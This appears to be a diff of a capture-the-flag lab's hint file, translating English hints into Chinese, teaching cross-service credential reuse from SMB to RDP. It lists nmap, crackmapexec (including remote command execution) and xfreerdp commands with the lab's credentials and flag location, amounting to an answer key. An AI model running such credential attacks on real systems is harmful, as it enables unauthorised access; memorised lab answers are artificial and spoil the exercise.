@@ -25,50 +25,47 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding Cross-Service Credential Reuse
+      ## 理解跨服务凭据复用
 
-      **Credential reuse** is one of the most common and dangerous security
-      weaknesses in enterprise networks. It occurs when the same username and
-      password combination is used across multiple services or systems.
+      **凭据复用**是企业网络中最常见、也最危险的安全弱点之一。它指的是同一个用户名与密码组合被用于多个服务或系统。
 
-      ### Why Cross-Service Reuse Matters
+      ### 为什么跨服务复用很关键
 
-      In real-world environments, administrators and users frequently:
-      - Use the same password for SMB, RDP, SSH, and other services
-      - Configure service accounts with identical credentials everywhere
-      - Fail to implement unique passwords per service or system
+      在真实环境中，管理员和用户经常会：
+      - 对 SMB、RDP、SSH 及其他服务使用同一个密码
+      - 在各处为服务账户配置完全相同的凭据
+      - 未能为每个服务或系统设置独立密码
 
-      ### The Attack Pattern
+      ### 攻击模式
 
-      The cross-service credential reuse attack follows this pattern:
-      1. **Discover credentials** on one service (e.g., SMB)
-      2. **Test those credentials** on other services (e.g., RDP)
-      3. **Gain expanded access** through successful authentication
+      跨服务凭据复用攻击遵循这样的模式：
+      1. 在某个服务（例如 SMB）上**发现凭据**
+      2. 在其他服务（例如 RDP）上**测试这些凭据**
+      3. 通过成功认证**获得更大的访问范围**
 
-      ### Services in This Lab
+      ### 本练习中的服务
 
-      This lab has two services running:
-      - **SMB (port 445)** - File sharing service
-      - **RDP (port 3389)** - Remote Desktop Protocol for graphical access
+      本练习运行两个服务：
+      - **SMB（445 端口）** - 文件共享服务
+      - **RDP（3389 端口）** - 用于图形化访问的远程桌面协议
 
-      ### Your Goal
+      ### 你的目标
 
-      You need to:
-      1. Discover or test credentials on the SMB service
-      2. Reuse those same credentials on the RDP service
-      3. Access the target system via RDP to find the flag
+      你需要：
+      1. 在 SMB 服务上发现或测试凭据
+      2. 在 RDP 服务上复用同一组凭据
+      3. 通过 RDP 访问目标系统以找到 Flag
 
-      Think about what tools allow you to connect to SMB and RDP services
-      from a Linux machine.
+      想一想，从 Linux 机器上有哪些工具可以连接 SMB 与 RDP 服务。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Tools for SMB and RDP Access
+      ## 用于 SMB 与 RDP 访问的工具
 
-      ### SMB Tools (Port 445)
+      ### SMB 工具（445 端口）
 
-      **smbclient** - Connect to SMB shares:
+      **smbclient** - 连接 SMB 共享：
       ```bash
       sudo apt install smbclient
 
@@ -79,7 +76,7 @@ hints:
       smbclient //<target>/<share> -U <username>%<password>
       ```
 
-      **crackmapexec** - Test credentials quickly:
+      **crackmapexec** - 快速测试凭据：
       ```bash
       sudo apt install crackmapexec
 
@@ -87,9 +84,9 @@ hints:
       crackmapexec smb <target> -u <username> -p <password>
       ```
 
-      ### RDP Tools (Port 3389)
+      ### RDP 工具（3389 端口）
 
-      **xfreerdp** - Linux RDP client:
+      **xfreerdp** - Linux 上的 RDP 客户端：
       ```bash
       sudo apt install freerdp2-x11
 
@@ -97,93 +94,91 @@ hints:
       xfreerdp /v:<target> /u:<username> /p:<password>
       ```
 
-      **Useful xfreerdp flags:**
-      | Flag | Purpose |
+      **xfreerdp 的常用选项：**
+      | 选项 | 用途 |
       |------|---------|
-      | `/v:<host>` | Target host |
-      | `/u:<user>` | Username |
-      | `/p:<pass>` | Password |
-      | `/cert:ignore` | Ignore certificate warnings |
-      | `/size:1280x720` | Set screen resolution |
-      | `/dynamic-resolution` | Auto-resize window |
+      | `/v:<host>` | 目标主机 |
+      | `/u:<user>` | 用户名 |
+      | `/p:<pass>` | 密码 |
+      | `/cert:ignore` | 忽略证书警告 |
+      | `/size:1280x720` | 设置屏幕分辨率 |
+      | `/dynamic-resolution` | 自动调整窗口大小 |
 
-      ### The Workflow
+      ### 工作流
 
-      1. Use `smbclient` or `crackmapexec` to verify credentials on SMB
-      2. Use `xfreerdp` to reuse those same credentials on RDP
-      3. Once connected via RDP, navigate the filesystem to find the flag
+      1. 用 `smbclient` 或 `crackmapexec` 在 SMB 上验证凭据
+      2. 用 `xfreerdp` 在 RDP 上复用同一组凭据
+      3. 通过 RDP 连接后，浏览文件系统查找 Flag
 
-      The key insight is that the **same credentials** work on **both services**.
+      关键思路是：**同一组凭据**对**两个服务**都有效。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Practical Cross-Service Credential Reuse Examples
+      ## 跨服务凭据复用的实际示例
 
-      ### Step 1: Scan Both Services
+      ### 步骤 1：扫描两个服务
       ```bash
       nmap -sV -p 445,3389 <target>
       ```
 
-      Expected output:
+      预期输出：
       ```
       PORT     STATE SERVICE       VERSION
       445/tcp  open  netbios-ssn   Samba smbd 4.x
       3389/tcp open  ms-wbt-server xrdp
       ```
 
-      ### Step 2: Test Credentials on SMB
+      ### 步骤 2：在 SMB 上测试凭据
       ```bash
       # Quick credential test with crackmapexec
       crackmapexec smb <target> -u admin -p password123
       ```
 
-      Expected output (successful):
+      预期输出（成功时）：
       ```
       SMB  <target>  445  TARGET  [+] admin:password123
       ```
 
-      The `[+]` indicates successful authentication.
+      `[+]` 表示认证成功。
 
       ```bash
       # List shares to explore
       smbclient -L //<target> -U admin%password123
       ```
 
-      ### Step 3: Test Same Credentials on RDP
+      ### 步骤 3：在 RDP 上测试同一组凭据
       ```bash
       # Connect via RDP with the same credentials
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       ```
 
-      If the credentials work, an RDP desktop session opens.
+      如果凭据有效，就会打开一个 RDP 桌面会话。
 
-      ### Step 4: Find the Flag via RDP
+      ### 步骤 4：通过 RDP 找到 Flag
 
-      Once connected via RDP, you have a desktop session. The flag file
-      is somewhere on the filesystem. Common locations to check:
-      - User's home directory
-      - Desktop
+      通过 RDP 连接后，你就拥有了一个桌面会话。Flag 文件就在文件系统的某个位置。常见的检查位置：
+      - 用户主目录
+      - 桌面
       - `/home/<username>/`
       - `/tmp/`
 
-      ### Alternative: Use SSH-like Access
+      ### 备选方案：使用类似 SSH 的访问方式
 
-      If the target also supports command-line access, you might be able
-      to read files directly without a full graphical session.
+      如果目标还支持命令行访问，你也许可以直接读取文件，而不必打开完整的图形会话。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Cross-Service Reuse Workflow
+      ## 逐步执行跨服务复用的工作流
 
-      ### Phase 1: Service Discovery
+      ### 阶段 1：服务发现
       ```bash
       # Identify running services
       nmap -sV -p 445,3389 <target>
       ```
 
-      ### Phase 2: Credential Verification on SMB
+      ### 阶段 2：在 SMB 上验证凭据
       ```bash
       # Test credentials on SMB
       crackmapexec smb <target> -u admin -p password123
@@ -197,24 +192,24 @@ hints:
       smb: \> exit
       ```
 
-      ### Phase 3: Cross-Service Credential Reuse on RDP
+      ### 阶段 3：在 RDP 上跨服务复用凭据
       ```bash
       # Test the SAME credentials on RDP
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       ```
 
-      ### Phase 4: Flag Retrieval via RDP
+      ### 阶段 4：通过 RDP 获取 Flag
 
-      Once your RDP session is active:
-      1. Open a terminal emulator (right-click desktop or find in menu)
-      2. Navigate to find the flag:
+      RDP 会话建立后：
+      1. 打开终端模拟器（右键点击桌面，或在菜单中查找）
+      2. 定位并查找 Flag：
          ```bash
          # Check home directory
          ls -la /home/admin/
          cat /home/admin/flag.txt
          ```
 
-      ### Alternative: crackmapexec for Both Services
+      ### 备选方案：用 crackmapexec 测试两个服务
       ```bash
       # Test SMB
       crackmapexec smb <target> -u admin -p password123
@@ -223,73 +218,70 @@ hints:
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      Both should show `[+]` indicating successful authentication,
-      proving the same credentials work on both services.
+      两者都应显示 `[+]`，表示认证成功，从而证明同一组凭据对两个服务都有效。
 
-      ### Key Insight
+      ### 关键思路
 
-      The flag is in `/home/admin/flag.txt`. You need RDP or another
-      method that gives you filesystem access to read it. SMB shares
-      may not expose this path directly, so RDP is the way in.
+      Flag 位于 `/home/admin/flag.txt`。你需要 RDP 或其他能提供文件系统访问的方法来读取它。SMB 共享可能不会直接暴露这个路径，所以 RDP 才是进入方式。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands to Solve This Lab
+      ## 解决本练习的精确命令
 
-      ### 1. Scan the Target
+      ### 1. 扫描目标
       ```bash
       nmap -sV -p 445,3389 <target>
       ```
 
-      ### 2. Verify Credentials on SMB
+      ### 2. 在 SMB 上验证凭据
       ```bash
       crackmapexec smb <target> -u admin -p password123
       ```
 
-      ### 3. Enumerate SMB Shares
+      ### 3. 枚举 SMB 共享
       ```bash
       smbclient -L //<target> -U admin%password123
       ```
 
-      You should see a share named `private`.
+      你应该会看到一个名为 `private` 的共享。
 
-      ### 4. Check the SMB Share
+      ### 4. 检查该 SMB 共享
       ```bash
       smbclient //<target>/private -U admin%password123 -c "ls"
       ```
 
-      ### 5. Connect via RDP with Same Credentials
+      ### 5. 用同一组凭据通过 RDP 连接
       ```bash
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       ```
 
-      ### 6. Read the Flag (Inside RDP Session)
+      ### 6. 读取 Flag（在 RDP 会话内）
 
-      Once the RDP desktop loads, open a terminal and run:
+      RDP 桌面加载后，打开终端并运行：
       ```bash
       cat /home/admin/flag.txt
       ```
 
-      ### Alternative: Use crackmapexec to Execute Commands
+      ### 备选方案：用 crackmapexec 执行命令
       ```bash
       # If crackmapexec supports command execution on this target:
       crackmapexec smb <target> -u admin -p password123 -x "cat /home/admin/flag.txt"
       ```
 
-      ### Alternative: Use smbclient If Flag Is Also in a Share
+      ### 备选方案：如果共享里也有 Flag，可用 smbclient
       ```bash
       smbclient //<target>/private -U admin%password123 -c "more flag.txt"
       ```
 
-      The primary path is: **SMB credentials --> RDP access --> read flag**.
+      主要路径是：**SMB 凭据 --> RDP 访问 --> 读取 Flag**。
 
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整的解题过程
 
-      ### Full Command Sequence
+      ### 完整命令序列
 
       ```bash
       # Step 1: Identify services
@@ -323,26 +315,24 @@ hints:
       # Output: OCR{...}
       ```
 
-      ### Summary
+      ### 小结
 
-      | Step | Action | Tool | Service |
+      | 步骤 | 操作 | 工具 | 服务 |
       |------|--------|------|---------|
-      | 1 | Port scan | `nmap` | Both |
-      | 2 | Test SMB creds | `crackmapexec smb` | SMB 445 |
-      | 3 | List shares | `smbclient -L` | SMB 445 |
-      | 4 | Test RDP creds | `crackmapexec rdp` | RDP 3389 |
-      | 5 | Connect RDP | `xfreerdp` | RDP 3389 |
-      | 6 | Read flag | `cat` | Filesystem |
+      | 1 | 端口扫描 | `nmap` | 两者 |
+      | 2 | 测试 SMB 凭据 | `crackmapexec smb` | SMB 445 |
+      | 3 | 列出共享 | `smbclient -L` | SMB 445 |
+      | 4 | 测试 RDP 凭据 | `crackmapexec rdp` | RDP 3389 |
+      | 5 | 连接 RDP | `xfreerdp` | RDP 3389 |
+      | 6 | 读取 Flag | `cat` | 文件系统 |
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - The credentials `admin:password123` worked on **both** SMB and RDP
-      - This demonstrates **cross-service credential reuse** - a single
-        compromised credential grants access to multiple services
-      - The flag was in `/home/admin/flag.txt`, accessible via RDP session
-      - In real assessments, always test discovered credentials against
-        every available service
-      - Submit the flag value in the format `OCR{...}`
+      - 凭据 `admin:password123` 在 SMB 和 RDP **两者**上都有效
+      - 这演示了**跨服务凭据复用**——一组泄露的凭据就能访问多个服务
+      - Flag 位于 `/home/admin/flag.txt`，可通过 RDP 会话读取
+      - 在真实评估中，始终用发现的凭据去测试每一个可用的服务
+      - 按 `OCR{...}` 格式提交 Flag 值
 
 credentials:
   - username: "admin"
